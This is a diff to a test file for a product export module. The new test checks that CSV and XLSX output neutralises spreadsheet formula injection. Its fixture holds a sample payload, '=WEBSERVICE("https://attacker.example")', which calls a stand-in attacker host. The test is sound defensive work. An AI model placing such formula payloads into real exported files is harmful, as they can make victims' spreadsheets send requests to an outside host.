@@ -1,3 +1,4 @@
+import { XLSX } from '@tuturuuu/ui/xlsx';
 import { readFileSync } from 'node:fs';
 import { dirname, resolve } from 'node:path';
 import { fileURLToPath } from 'node:url';
@@ -6,6 +7,7 @@ import {
   buildProductExportRows,
   loadProductsForExport,
   serializeProductExportCsv,
+  serializeProductExportWorkbook,
 } from './product-export';
 
 const operatorDirectory = dirname(fileURLToPath(import.meta.url));
@@ -118,6 +120,38 @@ describe('product export', () => {
     expect(serializeProductExportCsv(rows)).toContain(
       '"\'=HYPERLINK(""bad"")"'
     );
+  });
+
+  it('escapes localized rows in CSV and XLSX and keeps numbers numeric', () => {
+    const rows = [
+      {
+        '=Header': 'Poster - A3',
+        Note: '=WEBSERVICE("https://attacker.example")\nsecond',
+        Stock: -5,
+      },
+    ];
+
+    expect(serializeProductExportCsv(rows).split('\n')).toEqual([
+      `"'=Header","Note","Stock"`,
+      `"Poster - A3","'=WEBSERVICE(""https://attacker.example"")`,
+      `second","-5"`,
+    ]);
+
+    const workbook = XLSX.read(
+      serializeProductExportWorkbook(rows, 'Products'),
+      {
+        type: 'array',
+      }
+    );
+    const sheet = workbook.Sheets.Products;
+    expect(sheet?.A1).toMatchObject({ t: 's', v: "'=Header" });
+    expect(sheet?.A2).toMatchObject({ t: 's', v: 'Poster - A3' });
+    expect(sheet?.B2).toMatchObject({
+      t: 's',
+      v: `'=WEBSERVICE("https://attacker.example")\nsecond`,
+    });
+    expect(sheet?.B2?.f).toBeUndefined();
+    expect(sheet?.C2).toMatchObject({ t: 'n', v: -5 });
   });
 
   it('places the labeled export dropdown on stock and catalog product toolbars', () => {
